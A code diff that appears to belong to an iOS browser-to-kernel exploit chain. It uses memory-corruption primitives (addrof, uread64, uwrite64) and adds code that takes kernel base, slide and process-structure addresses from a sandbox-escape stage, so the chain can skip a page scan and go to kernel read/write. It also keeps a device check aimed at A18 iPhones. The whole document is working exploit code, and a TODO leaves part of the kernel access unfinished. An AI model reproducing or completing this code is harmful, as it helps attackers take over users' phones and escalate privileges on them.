@@ -22,6 +22,11 @@
   }
   // Re-read _marker_surface from func_offsets_buffer (now set by fcall_init)
   _marker_surface = uread64(func_offsets_buffer + 14n * 0x8n);
+  // Read kernel addresses from sbx1 (func_offsets entries 15-18)
+  let _sbx_kernel_base  = uread64(func_offsets_buffer + 15n * 0x8n);
+  let _sbx_kernel_slide = uread64(func_offsets_buffer + 16n * 0x8n);
+  let _sbx_kernproc     = uread64(func_offsets_buffer + 17n * 0x8n);
+  let _sbx_our_proc     = uread64(func_offsets_buffer + 18n * 0x8n);
   // DIAG: verify _marker_surface is valid (should be surface_address_remote)
   write64(uread64(addrof(func_offsets_array) + 0x10n) + 0x3F08n, _marker_surface); // store raw value for sbx1 to read
   // DIAG: mark that we passed fcall_init
@@ -1489,7 +1494,18 @@
     uwrite64(_marker_surface + 0x3F08n, 0x5047463600000000n); // "PGF6"
     // === END DIAG ===
 
-    if (strstr(device_machine, get_cstring("iPhone17,")) != 0n) {
+    // Check if sbx1 provided kernel addresses via func_offsets
+    if (_sbx_kernel_base > 0xFFFFFFF000000000n && _sbx_kernproc != 0n) {
+      LOG("[+] sbx1 provided kernel addresses — bypassing page scan");
+      LOG(`[+] kernel_base=${_sbx_kernel_base.hex()} slide=${_sbx_kernel_slide.hex()}`);
+      LOG(`[+] kernproc=${_sbx_kernproc.hex()} our_proc=${_sbx_our_proc.hex()}`);
+      uwrite64(_marker_surface + 0x3F08n, 0x5342583100000000n); // "SBX1" - using sbx1 addresses
+      pe_init();
+      // Skip pe_v1/pe_v2 — go directly to kernel r/w using sbx1's addresses
+      // TODO: implement direct kernel r/w using _sbx_kernproc, _sbx_our_proc
+      // For now, save the addresses as globals for use by early_kread64 etc.
+      // The existing krw code needs kernel_base and kernel_slide
+    } else if (strstr(device_machine, get_cstring("iPhone17,")) != 0n) {
       LOG("[+] Running on A18 Devices");
       is_a18_devices = true;
       sleep(8n);
